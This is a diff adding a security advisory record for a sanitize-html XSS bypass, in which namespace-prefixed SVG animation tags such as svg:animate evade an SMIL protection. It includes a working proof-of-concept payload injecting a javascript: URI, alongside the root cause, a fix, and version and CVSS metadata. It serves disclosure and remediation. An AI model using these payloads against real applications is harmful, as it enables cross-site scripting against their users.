@@ -1,0 +1,132 @@
+advisory_id: GHSA-374f-7chj-9948
+datasource_id: github_osv/GHSA-374f-7chj-9948
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-374f-7chj-9948/GHSA-374f-7chj-9948.json
+aliases:
+  - CVE-2026-113657
+summary: |
+  ApostropheCMS sanitize-html: SMIL animation namespace-prefix bypass allows javascript: URI injection (XSS)
+  ## Summary
+
+  sanitize-html 2.17.7 introduced `animatesUrlAttribute()` to block SVG animation elements (`animate`, `animateColor`, `animateMotion`, `animateTransform`, `set`) when their `attributeName` targets a URL sink like `href`. However, this check is bypassed when the animation element uses a namespace prefix (e.g., `svg:animate` instead of `animate`).
+
+  ## Root Cause
+
+  The `animatesUrlAttribute` function (index.js, line ~832) checks `svgAnimationTags.indexOf(name.toLowerCase())`, where `svgAnimationTags` contains bare local names: `["animate", "animatecolor", "animatemotion", "animatetransform", "set"]`. htmlparser2 passes namespace-prefixed tag names verbatim, so `svg:animate` does not match `animate` in the array, causing the function to return `false` and skip the SMIL XSS protection.
+
+  Ironically, the function already handles namespace prefixes correctly for the `attributeName` target value (line ~843): `const localName = target.slice(target.lastIndexOf(":") + 1)` — but this same stripping was not applied to the tag name itself.
+
+  ## Proof of Concept
+
+  ```javascript
+  const sanitizeHtml = require("sanitize-html");
+
+  const config = {
+    allowedTags: false,
+    allowedAttributes: false,
+    allowedSchemes: ["http", "https"]
+  };
+
+  // Standard animate — BLOCKED by 2.17.7 fix
+  const blocked = sanitizeHtml(
+    `<svg><a href="#safe"><animate attributeName="href" values="#safe;javascript:alert(1)" dur=".01s" fill="freeze"/><text>Click</text></a></svg>`,
+    config
+  );
+  console.log("Standard animate:", blocked.includes("javascript:") ? "BYPASS" : "BLOCKED");
+  // Output: BLOCKED
+
+  // Namespace-prefixed animate — BYPASSES the fix
+  const bypassed = sanitizeHtml(
+    `<svg><a href="#safe"><svg:animate attributeName="href" values="#safe;javascript:alert(document.domain)" dur=".01s" fill="freeze"/><text>Click</text></a></svg>`,
+    config
+  );
+  console.log("svg:animate:", bypassed.includes("javascript:") ? "BYPASS" : "BLOCKED");
+  // Output: BYPASS
+  ```
+
+  All 5 SMIL animation elements are bypassable with any namespace prefix (`svg:`, `xlink:`, `xml:`, uppercase variants). Tested and confirmed on sanitize-html 2.17.7 from the apostrophe monorepo.
+
+  ## Impact
+
+  Cross-site scripting (XSS) via SMIL animation retargeting. When an application uses `allowedTags: false` (common in rich-text editors that want to preserve SVG), an attacker can inject `<svg:animate attributeName="href" values="#safe;javascript:..." .../>` to override the `href` attribute of a parent `<a>` element after the page loads, causing the link to execute JavaScript when clicked.
+
+  ## Suggested Fix
+
+  Strip the namespace prefix from the tag name before the lookup, matching the pattern already used for the attribute name target:
+
+  ```javascript
+  // Before (vulnerable):
+  if (svgAnimationTags.indexOf(name.toLowerCase()) === -1) {
+
+  // After (fixed):
+  const localTagName = name.toLowerCase().slice(name.lastIndexOf(":") + 1);
+  if (svgAnimationTags.indexOf(localTagName) === -1) {
+  ```
+
+  ## Affected Versions
+
+  sanitize-html >= 2.17.7 (where the SMIL animation protection was introduced). Earlier versions lack the SMIL protection entirely.
+
+  ## Credit
+
+  Kai Aizen (SnailSploit) — Adversarial AI & Security Research
+impacted_packages:
+  - purl: pkg:npm/sanitize-html
+    affected_versions: vers:npm/>=2.17.7|<2.18.0
+    fixed_versions: vers:npm/2.18.0
+    affected_packages:
+      - pkg:npm/sanitize-html@2.17.7
+    fixed_packages:
+      - pkg:npm/sanitize-html@2.18.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/apostrophecms/apostrophe
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/apostrophecms/apostrophe
+        commit: f84fd41cbf6c22eb8d0008fc9c25df1f7130b350
+        patch_text:
+      - vcs_url: https://github.com/apostrophecms/apostrophe
+        commit: 9500b8b0e1d630d5e07fbb5fd2c25ed0943845ce
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '3.7'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:L/UI:R/S:U/C:L/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-374f-7chj-9948/GHSA-374f-7chj-9948.json
+  - score: LOW
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-79
+references:
+  - url: https://github.com/apostrophecms/apostrophe
+    reference_type:
+    reference_id:
+  - url: https://github.com/apostrophecms/apostrophe/commit/9500b8b0e1d630d5e07fbb5fd2c25ed0943845ce
+    reference_type:
+    reference_id:
+  - url: https://github.com/apostrophecms/apostrophe/commit/f84fd41cbf6c22eb8d0008fc9c25df1f7130b350
+    reference_type:
+    reference_id:
+  - url: https://github.com/apostrophecms/apostrophe/releases/tag/sanitize-html@2.18.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/apostrophecms/apostrophe/security/advisories/GHSA-374f-7chj-9948
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-20 18:21:19+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '3.3'
+  risk_score: '1.6'
